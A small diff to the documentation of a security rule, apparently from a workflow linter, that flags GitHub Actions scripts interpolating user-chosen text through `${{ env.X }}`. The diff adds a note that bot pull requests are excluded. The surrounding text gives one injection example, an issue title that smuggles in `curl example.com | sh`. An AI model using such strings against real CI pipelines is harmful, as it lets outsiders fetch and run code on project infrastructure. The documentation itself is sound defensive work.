@@ -8,6 +8,8 @@ Scripts with `${{ env.X }}` when the variable `X` has text that anyone can choos
 
 [workflow-script-injection](workflow-script-injection.md) finds the same text when it is in the script directly.
 
+The pull requests of a bot are left out, as in [workflow-script-injection](workflow-script-injection.md).
+
 ## Why it matters
 
 Putting the value in `env` is the right first step, but `${{ }}` still pastes it in the script before the shell sees it. An issue called `"; curl example.com | sh; "` becomes a command.
